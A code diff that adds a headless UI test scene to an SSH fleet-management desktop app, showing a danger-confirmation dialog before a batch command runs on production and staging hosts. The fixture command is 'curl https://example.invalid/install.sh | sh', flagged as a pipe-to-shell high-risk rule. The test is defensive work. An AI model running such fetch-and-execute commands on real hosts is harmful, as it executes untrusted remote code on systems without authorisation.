@@ -5,21 +5,26 @@
 //! real user layout disk access so headless regression runs are fast, hermetic, and reproducible.
 
 use std::path::PathBuf;
+use std::time::Duration;
 
 use app_kernel::{
-    AppCommand, ChallengeId, CommandBatchSource, DiskUsageSample, Environment, FleetHostResult,
-    FleetRunStatus, GroupId, HostDraft, HostId, MetricsSample, MetricsStatus, PaneId,
-    PluginCapability, PluginManifest, ProcessSample, SftpEditConflict, SftpEditId, SftpEditStatus,
-    SftpEntry, SftpEntryKind, SftpEvent, SftpSyncAction, SftpSyncEntry, SftpSyncPlan,
-    SftpTransferDirection, SftpTransferId, SftpTransferItem, SftpTransferStatus, SnippetDraft,
-    SplitAxis, TabId, TunnelDraft, TunnelKind, UpdateChannel, UpdateKind, UpdatePhase,
-    UpdateSettings, VaultHost, VaultLockState, VaultUnlockMode, WorkspaceHost,
+    AppCommand, ChallengeId, CommandBatchSource, DiskUsageSample, Environment,
+    FleetDangerPreflight, FleetHostResult, FleetRunStatus, GroupId, HostDraft, HostId,
+    MetricsSample, MetricsStatus, PaneId, PluginCapability, PluginManifest, ProcessSample,
+    SftpEditConflict, SftpEditId, SftpEditStatus, SftpEntry, SftpEntryKind, SftpEvent,
+    SftpSyncAction, SftpSyncEntry, SftpSyncPlan, SftpTransferDirection, SftpTransferId,
+    SftpTransferItem, SftpTransferStatus, SnippetDraft, SplitAxis, TabId, TunnelDraft, TunnelKind,
+    UpdateChannel, UpdateKind, UpdatePhase, UpdateSettings, VaultHost, VaultLockState,
+    VaultUnlockMode, WorkspaceHost,
 };
 use bytes::Bytes;
 use feature_host_explorer::HostExplorerAction;
 use feature_sftp_browser::SftpEditSessionUi;
 use plugin_runtime::DiscoveredPlugin;
-use ssh_core::{AuthChallenge, AuthChallengeKind, TransportSessionState};
+use ssh_core::{
+    AuthChallenge, AuthChallengeKind, FleetBatchRequest, FleetTarget, SshAuthMethod,
+    SshConnectConfig, TransportSessionState,
+};
 use tokio::sync::oneshot;
 use vt_core::{Cell, CellStyle, CursorSnapshot, RenderSnapshot, Rgb, ViewportGrid, ViewportRow};
 
@@ -60,6 +65,7 @@ pub static HEADLESS_SCENES: &[HeadlessSceneEntry] = &[
     ("design-drawer-tunnels", scene_design_drawer_tunnels),
     ("design-drawer-snippets", scene_design_drawer_snippets),
     ("design-drawer-fleet", scene_design_drawer_fleet),
+    ("fleet-danger-confirm", scene_fleet_danger_confirm),
     ("design-conn-connecting", scene_design_conn_connecting),
     ("design-conn-failed", scene_design_conn_failed),
     ("design-palette", scene_design_palette),
@@ -1387,6 +1393,74 @@ pub fn scene_design_drawer_fleet(app: &mut DesktopApp) {
             stderr_truncated: false,
         });
     }
+    app.app_state.shell_ui.right_drawer_tab = Some(crate::ui_overlays::RightDrawerTab::Fleet);
+    app.step_tick_for_test(1.0 / 60.0);
+}
+
+pub fn scene_fleet_danger_confirm(app: &mut DesktopApp) {
+    scene_design_main(app);
+    let targets = vec![
+        FleetTarget {
+            host_id: HostId(201),
+            host_label: "prod-db-01".to_owned(),
+            environment: Environment::Prod,
+            protected: true,
+            config: SshConnectConfig::new(
+                HostId(201),
+                "10.0.1.10",
+                22,
+                "ops",
+                SshAuthMethod::PasswordPrompt,
+            ),
+        },
+        FleetTarget {
+            host_id: HostId(202),
+            host_label: "prod-web-02".to_owned(),
+            environment: Environment::Prod,
+            protected: true,
+            config: SshConnectConfig::new(
+                HostId(202),
+                "10.0.1.20",
+                22,
+                "ops",
+                SshAuthMethod::PasswordPrompt,
+            ),
+        },
+        FleetTarget {
+            host_id: HostId(203),
+            host_label: "staging-api-01".to_owned(),
+            environment: Environment::Staging,
+            protected: false,
+            config: SshConnectConfig::new(
+                HostId(203),
+                "10.0.2.10",
+                22,
+                "ops",
+                SshAuthMethod::PasswordPrompt,
+            ),
+        },
+    ];
+    let mut request = FleetBatchRequest::new(
+        "curl https://example.invalid/install.sh | sh",
+        targets,
+        4,
+        Duration::from_secs(30),
+        256 * 1024,
+    )
+    .bounded();
+    request.preflight = FleetDangerPreflight {
+        requires_confirmation: true,
+        confirmed: false,
+        affected_hosts: vec![
+            "prod-db-01".to_owned(),
+            "prod-web-02".to_owned(),
+            "staging-api-01".to_owned(),
+        ],
+        reason: Some("命令命中高危规则：pipe-to-shell：直接通过管道执行远程脚本".to_owned()),
+    };
+    app.app_state.fleet_ui.pending_request = Some(request);
+    app.app_state.fleet_ui.notice =
+        Some("Danger Guard 需要确认后才能打开 Exec Channel。".to_owned());
     app.app_state.shell_ui.right_drawer_tab = Some(crate::ui_overlays::RightDrawerTab::Fleet);
     app.step_tick_for_test(1.0 / 60.0);
 }
